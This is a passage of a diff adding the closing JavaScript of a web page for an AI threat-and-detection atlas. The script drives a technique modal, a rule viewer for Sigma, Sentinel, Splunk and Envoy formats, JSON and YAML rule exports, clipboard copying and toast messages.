+      protoContainer.innerHTML = t.protocols.map(pr => 
+        `<span class="px-2 py-0.5 rounded text-xs font-mono bg-surface-800 text-cyan-300 border border-surface-700">${pr}</span>`
+      ).join('');
+
+      document.getElementById('modal-sigma-code').textContent = t.sigma;
+      document.getElementById('modal-gateway-code').textContent = t.gateway;
+
+      document.getElementById('modal-backdrop').classList.remove('hidden');
+      document.getElementById('technique-modal').classList.remove('hidden');
+      document.getElementById('technique-modal').classList.add('flex');
+    }
+
+    function closeTechniqueModal() {
+      document.getElementById('technique-modal').classList.add('hidden');
+      document.getElementById('technique-modal').classList.remove('flex');
+      document.getElementById('modal-backdrop').classList.add('hidden');
+    }
+
+    // Detection Engineering Studio
+    function populateStudioDropdown() {
+      const select = document.getElementById('studio-tech-select');
+      select.innerHTML = '';
+      ATLAS_TECHNIQUES.forEach(t => {
+        const opt = document.createElement('option');
+        opt.value = t.id;
+        opt.textContent = `${t.id} - ${t.name} (${t.tactic})`;
+        if (t.id === currentStudioTech.id) opt.selected = true;
+        select.appendChild(opt);
+      });
+    }
+
+    function switchStudioTarget(target) {
+      currentStudioTarget = target;
+      ['sigma', 'sentinel', 'splunk', 'envoy'].forEach(tgt => {
+        const btn = document.getElementById(`btn-target-${tgt}`);
+        if (tgt === target) {
+          btn.className = "py-1 rounded bg-brand-500/20 text-brand-300 border border-brand-500/40";
+        } else {
+          btn.className = "py-1 rounded text-slate-400 hover:text-white";
+        }
+      });
+      updateStudioDisplay();
+    }
+
+    function updateStudioDisplay() {
+      const selectedId = document.getElementById('studio-tech-select').value;
+      currentStudioTech = ATLAS_TECHNIQUES.find(t => t.id === selectedId) || ATLAS_TECHNIQUES[0];
+
+      const titleEl = document.getElementById('studio-output-title');
+      const codeEl = document.getElementById('studio-code-block');
+      const indicator = document.getElementById('studio-syntax-indicator');
+
+      if (currentStudioTarget === 'sigma') {
+        titleEl.textContent = `Canonical Sigma Rule: ${currentStudioTech.id}`;
+        codeEl.textContent = currentStudioTech.sigma;
+        indicator.className = "w-2 h-2 rounded-full bg-cyan-400";
+      } else if (currentStudioTarget === 'sentinel') {
+        titleEl.textContent = `Microsoft Sentinel (KQL): ${currentStudioTech.id}`;
+        codeEl.textContent = currentStudioTech.sentinel;
+        indicator.className = "w-2 h-2 rounded-full bg-blue-400";
+      } else if (currentStudioTarget === 'splunk') {
+        titleEl.textContent = `Splunk (SPL): ${currentStudioTech.id}`;
+        codeEl.textContent = currentStudioTech.splunk;
+        indicator.className = "w-2 h-2 rounded-full bg-emerald-400";
+      } else if (currentStudioTarget === 'envoy') {
+        titleEl.textContent = `Envoy Proxy / WAF CEL Policy: ${currentStudioTech.id}`;
+        codeEl.textContent = currentStudioTech.gateway;
+        indicator.className = "w-2 h-2 rounded-full bg-violet-400";
+      }
+    }
+
+    // Dynamic Exporters (JSON & YAML)
+    function exportAllRulesJSON() {
+      const exportData = {
+        framework: "Aegis-AI: Agentic Threat & Detection Atlas",
+        author: "Trishul Sinha",
+        version: "1.2",
+        exported_at: new Date().toISOString(),
+        total_vectors: ATLAS_TECHNIQUES.length,
+        techniques: ATLAS_TECHNIQUES
+      };
+
+      const dataStr = "data:text/json;charset=utf-8," + encodeURIComponent(JSON.stringify(exportData, null, 2));
+      const downloadAnchor = document.createElement('a');
+      downloadAnchor.setAttribute("href", dataStr);
+      downloadAnchor.setAttribute("download", "Trishul_Sinha_Atlas_Rules_v1.2.json");
+      document.body.appendChild(downloadAnchor);
+      downloadAnchor.click();
+      downloadAnchor.remove();
+      showToast("Downloaded all 14 Atlas Rules (JSON)");
+    }
+
+    function exportAllRulesYAML() {
+      let yamlContent = `# Aegis-AI Threat & Detection Matrix v1.2\n# Author: Trishul Sinha\n# Exported: ${new Date().toISOString()}\n---\n`;
+      ATLAS_TECHNIQUES.forEach(t => {
+        yamlContent += `${t.sigma}\n---\n`;
+      });
+
+      const dataStr = "data:text/yaml;charset=utf-8," + encodeURIComponent(yamlContent);
+      const downloadAnchor = document.createElement('a');
+      downloadAnchor.setAttribute("href", dataStr);
+      downloadAnchor.setAttribute("download", "Trishul_Sinha_Sigma_Corpus_v1.2.yaml");
+      document.body.appendChild(downloadAnchor);
+      downloadAnchor.click();
+      downloadAnchor.remove();
+      showToast("Downloaded Sigma Rule Corpus (YAML)");
+    }
+
+    // Clipboard and Notification Utilities
+    function copyCode(elementId) {
+      const code = document.getElementById(elementId).textContent;
+      const temp = document.createElement('textarea');
+      temp.value = code;
+      document.body.appendChild(temp);
+      temp.select();
+      try {
+        document.execCommand('copy');
+        showToast('Rule copied to clipboard');
+      } catch (err) {
+        showToast('Unable to copy');
+      }
+      document.body.removeChild(temp);
+    }
+
+    function showToast(msg) {
+      const toast = document.getElementById('toast');
+      document.getElementById('toast-msg').textContent = msg;
+      toast.classList.remove('opacity-0', 'translate-y-12');
+      toast.classList.add('opacity-100', 'translate-y-0');
+      setTimeout(() => {
+        toast.classList.add('opacity-0', 'translate-y-12');
+        toast.classList.remove('opacity-100', 'translate-y-0');
+      }, 2400);
+    }
+
+    function toggleMobileMenu() {
+      const m = document.getElementById('mobile-menu');
+      m.classList.toggle('hidden');
+    }
+  </script>
+</body>
+</html>
